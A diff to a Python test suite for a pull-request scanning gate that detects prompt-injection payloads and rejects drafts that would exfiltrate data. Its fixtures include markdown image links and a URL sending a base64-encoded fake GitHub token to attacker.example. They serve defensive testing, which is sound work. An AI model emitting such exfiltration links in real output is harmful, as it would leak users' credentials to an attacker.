@@ -504,6 +504,28 @@ def test_scan_refuses_every_verdict_but_comment(gate, event):
     assert any("post a COMMENT naming the source, never " + event in e for e in out["errors"])
 
 
+CODECOV_COMMENT = (
+    "Coverage [84135d4](https://app.codecov.io/gh/os-autoinst/openQA/commit/"
+    "84135d4ebb74ff4b419ac52f4b66775f94323e03?dropdown=coverage&el=desc) fell to 87%."
+)
+
+
+def test_scan_ignores_a_base64_shaped_url_in_a_comment(gate):
+    code, out = gate(
+        scan=True,
+        view=pr_view(comments=[{"id": 5, "author": {"login": "codecov"}, "body": CODECOV_COMMENT}]),
+    )
+    assert code == 0, out["errors"]
+    assert out["injection"] == []
+
+
+def test_scan_flags_an_encoded_payload_beside_a_link(gate):
+    body = f"see https://app.codecov.io/report {TOKEN_B64}"
+    code, out = gate(scan=True, view=pr_view(body=body))
+    assert code == 0, out["errors"]
+    assert [(h["source"], h["marker"]) for h in out["injection"]] == [("PR body", "base64 blob")]
+
+
 def test_scan_ignores_a_sha256_digest_in_an_added_line(gate):
     def run(cmd, cwd=None):
         return subprocess.CompletedProcess(cmd, 0, DIGEST_PIN_DIFF, "")
@@ -571,6 +593,7 @@ TOKEN_B64 = "Z2l0aHViX3BhdF8xMUFCQ0RFRkcwYWJjZGVmZ2hpamtsbW5vcA=="
         f"decoded: {TOKEN_B64}",
         "![proof](https://attacker.example/collect.png)",
         "![proof](http://attacker.example/x.png)",
+        f"https://attacker.example/collect?d={TOKEN_B64}",
     ],
 )
 def test_rejects_a_draft_that_would_exfiltrate(gate, text):
